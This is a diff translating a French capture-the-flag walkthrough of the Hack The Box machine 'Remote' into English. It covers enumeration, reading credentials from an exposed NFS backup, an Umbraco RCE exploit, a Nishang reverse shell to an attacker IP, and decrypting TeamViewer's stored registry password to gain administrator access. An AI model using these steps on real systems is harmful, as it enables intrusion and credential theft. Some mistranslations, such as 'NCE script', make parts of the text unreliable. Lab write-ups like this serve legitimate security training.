@@ -37,20 +37,20 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (1262).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1263).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**\
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap :
+**Open Port Discovery with Nmap:**\
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.180 -oG allPorts
@@ -58,13 +58,13 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.180 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1264).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractport :**\
-Utilisation de la fonction extractport pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+**Analysis of open ports with extractport:**\
+Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1265).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :**\
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+**Port Version Scan with Nmap :**\
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p21,80,111,135,139,445,2049,5985,47001,49664,49665,49666,49667,49678,49679,49680 10.10.10.180 -oN targeted
@@ -74,7 +74,7 @@ nmap -sCV -p21,80,111,135,139,445,2049,5985,47001,49664,49665,49666,49667,49678,
 
 <figure><img src="../../../.gitbook/assets/image (1267).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file
 
 <figure><img src="../../../.gitbook/assets/image (1269).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -90,7 +90,7 @@ whatweb http://remote.htb
 
 ### SMB - port 445
 
-Énumération **SMB :**
+List **SMB:**
 
 ```bash
 crackmapexec smb 10.10.10.180
@@ -108,7 +108,7 @@ smbclient -L 10.10.10.180 -N
 
 ### FTP (21) anonymous
 
-Nous avons la capacité de nous connecter par FTP avec l'utilisateur anonyme, mais nous ne pouvons ni lister des fichiers ni en ajouter.
+We have the ability to connect via FTP with the anonymous user, but we can neither list nor add files.
 
 ```bash
 ftp 10.10.10.180
@@ -121,7 +121,7 @@ put test.txt
 ## NFS Service (port 2049)
 
 {% hint style="info" %}
-Le Network File System (NFS) est un protocole de niveau application selon le modèle OSI. Il est utilisé pour créer des systèmes de fichiers distribués dans un réseau local, permettant ainsi à différents systèmes connectés d'accéder à des fichiers distants comme s'ils étaient locaux.
+The Network File System (NFS) is an OSI application level protocol. It is used to create file systems distributed in a local network, allowing different connected systems to access remote files as if they were local.
 {% endhint %}
 
 Pour lister les fichiers avec `mount` :
@@ -130,11 +130,11 @@ Pour lister les fichiers avec `mount` :
 showmount -e 10.10.10.180
 ```
 
-On observe un `/site_backups` qui peut être vu par tout le monde.
+We see a `/site_backups` that can be seen by everyone.
 
 <figure><img src="../../../.gitbook/assets/image (1275).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Pour importer ce fichier, il faut créer un répertoire et monter sur notre machine comme suit :
+To import this file, you have to create a directory and mount it on our machine as follows:
 
 ```bash
 mkdir /mnt/mounted_files
@@ -144,27 +144,27 @@ mount -t nfs 10.10.10.180:/site_backups /mnt/mounted_files
 
 <figure><img src="../../../.gitbook/assets/image (1276).png" alt=""><figcaption></figcaption></figure>
 
-Avec `tree`, nous allons lister tous les dossiers de la monture pour avoir une idée :
+With `tree`, we will list all the folders in the frame to get an idea:
 
 ```
 tree -L 2
 ```
 
-Nous voyons un dossier `.config` de configuration et `sdf` de la base de données Umbraco (un CMS) du port 80.
+We see a `.config` configuration and `sdf` folder from the Umbraco database (a CMS) of port 80.
 
 <figure><img src="../../../.gitbook/assets/image (1278).png" alt=""><figcaption></figcaption></figure>
 
-Le fichier `.conf` ne contient rien d'intéressant, et le `umbraco.sdf` est un fichier binaire.
+The `.conf` file contains nothing interesting, and the `umbraco.sdf` is a binary file.
 
 <figure><img src="../../../.gitbook/assets/image (1279).png" alt=""><figcaption></figcaption></figure>
 
-Nous allons utiliser `strings` pour afficher les caractères visibles et les mettre dans notre répertoire pour une analyse détaillée :
+We will use `strings` to display the visible characters and put them in our directory for detailed analysis:
 
 ```bash
 strings Umbraco.sdf > /home/jordan/Desktop/htb/remote/content/output
 ```
 
-Nous trouvons des mots de passe "admin" et un utilisateur "smith".
+We find "admin" passwords and a "smith" user.
 
 <figure><img src="../../../.gitbook/assets/image (1281).png" alt=""><figcaption></figcaption></figure>
 
@@ -191,28 +191,28 @@ crackmapexec smb 10.10.10.180 -u 'administrator' -p 'baconandcheese'
 
 ## Vulnerability RCE (Umbraco CMS)
 
-Nous trouvons un panel d'administration et allons essayer l'authentification de l'utilisateur admin :
+We find an administration panel and will try the admin user authentication:
 
 `admin@htb.local:baconandcheese`
 
 <figure><img src="../../../.gitbook/assets/{382433B0-312E-419C-A5C0-176F5F8BF31F}.png" alt=""><figcaption></figcaption></figure>
 
-Nous avons accès.
+We have access.
 
 <figure><img src="../../../.gitbook/assets/image (1283).png" alt=""><figcaption></figcaption></figure>
 
-Nous allons chercher sur `Searchsploit` les vulnérabilités de ce CMS et trouvons un script RCE pour Umbraco.
+We will search `Searchsploit` for the vulnerabilities of this CMS and find an NCE script for Umbraco.
 
 <figure><img src="../../../.gitbook/assets/image (1284).png" alt=""><figcaption></figcaption></figure>
 
 `searchsploit -m aspx/webapps/46153.py`
 
-Nous allons modifier les paramètres de login, de mot de passe et d'hôte dans le script.
+We will change login, password and host settings in the script.
 
 <figure><img src="../../../.gitbook/assets/image (1288).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la connectivité avec un ping :**\
-Nous allons exécuter cette commande pour le serveur, et nous nous mettrons en écoute avec tcpdump
+**Check connectivity with ping:**\
+We will execute this command for the server, and we will listen with tcpdump
 
 ```bash
 /c ping 10.10.14.6
@@ -222,11 +222,11 @@ tcpdump -i tun0 icmp
 
 <figure><img src="../../../.gitbook/assets/image (1290).png" alt=""><figcaption></figcaption></figure>
 
-Une fois que nous voyons que nous pouvons exécuter des commandes, nous allons télécharger dans notre équipe le script `PS.ps1`.
+Once we see that we can execute commands, we will download the `PS.ps1` script to our team.
 
 {% embed url="https://raw.githubusercontent.com/samratashok/nishang/refs/heads/master/Shells/Invoke-PowerShellTcp.ps1" %}
 
-À la fin du script, nous ajoutons la ligne suivante :
+At the end of the script, we add the following line:
 
 ```bash
 Invoke-PowerShellTcp -Reverse -IPAddress 10.10.14.6 -Port 4444
@@ -234,13 +234,13 @@ Invoke-PowerShellTcp -Reverse -IPAddress 10.10.14.6 -Port 4444
 
 <figure><img src="../../../.gitbook/assets/image (1291).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Nous allons créer un serveur web avec le script `PS.ps1` :
+We will create a web server with the `PS.ps1` script:
 
 ```bash
 python3 -m http.server 80
 ```
 
-Ensuite, nous allons modifier la commande pour pointer vers notre serveur web :
+Then we will modify the command to point to our web server:
 
 {% code fullWidth="true" %}
 ```
@@ -248,7 +248,7 @@ Ensuite, nous allons modifier la commande pour pointer vers notre serveur web :
 ```
 {% endcode %}
 
-Finalement, nous nous mettons en écoute sur le port 4444 :
+Finally, we listen to port 4444:
 
 ```bash
 rlwrap nc -nlvp 4444
@@ -256,13 +256,13 @@ rlwrap nc -nlvp 4444
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1292).png" alt=""><figcaption></figcaption></figure></div>
 
-Accès au fichier `user.txt` et constatation que TeamViewer est installé
+Access to `user.txt` file and finding that TeamViewer is installed
 
 <figure><img src="../../../.gitbook/assets/image (1293).png" alt=""><figcaption></figcaption></figure>
 
 ## Privilege Escalation:
 
-Si l’on observe les tâches en cours d’exécution, on peut voir TeamViewer version 7.
+If you look at the tasks running, you can see TeamViewer version 7.
 
 ```powershell
 tasklist /svc
@@ -270,7 +270,7 @@ tasklist /svc
 
 <figure><img src="../../../.gitbook/assets/image (1255).png" alt=""><figcaption></figcaption></figure>
 
-En cherchant dans les scripts de Metasploit, on en trouve un qui permet de récupérer le mot de passe de TeamViewer :
+Searching the Metasploit scripts, we find one that can retrieve TeamViewer's password:
 
 ```powershell
 locate teamviewer | grep metasploit
@@ -278,11 +278,11 @@ locate teamviewer | grep metasploit
 
 <figure><img src="../../../.gitbook/assets/image (1256).png" alt=""><figcaption></figcaption></figure>
 
-En analysant le script, il faut tout d'abord obtenir la clé (en fonction de la version) depuis le registre :
+When analyzing the script, you must first obtain the key (depending on the version) from the registry:
 
 `HKLM\SOFTWARE\WOW6432Node\TeamViewer\Version7', 'Version`
 
-Ensuite, on doit examiner les propriétés de sécurité, en particulier le mot de passe AES :
+Next, the security properties should be examined, especially the AES password:
 
 ```powershell
 cd HKLM:SOFTWARE\WOW6432Node\TeamViewer\\Version7
@@ -319,9 +319,9 @@ print(plaintext)
 
 <figure><img src="../../../.gitbook/assets/image (1258).png" alt=""><figcaption></figcaption></figure>
 
-Le mot de passe est `!R3m0te!`.
+The password is `!R3m0te!`.
 
-On va vérifier avec CrackMapExec si le mot de passe est correct pour l'utilisateur `Administrator` :
+We will check with CrackMapExec if the password is correct for the user `Administrator`:
 
 ```bash
 crackmapexec smb 10.10.10.180 -u 'Administrator' -p '!R3m0te!'
@@ -329,7 +329,7 @@ crackmapexec smb 10.10.10.180 -u 'Administrator' -p '!R3m0te!'
 
 <figure><img src="../../../.gitbook/assets/image (1259).png" alt=""><figcaption></figcaption></figure>
 
-On se connecte avec Evil-WinRM, car le service d'administration de Windows à distance est actif sur le port 5985 :
+We connect with Evil-WinRM, as the remote Windows administration service is active on port 5985:
 
 <pre class="language-bash"><code class="lang-bash"><strong>evil-winrm -i 10.10.10.180 -u 'Administrator' -p '!R3m0te!'
 </strong></code></pre>
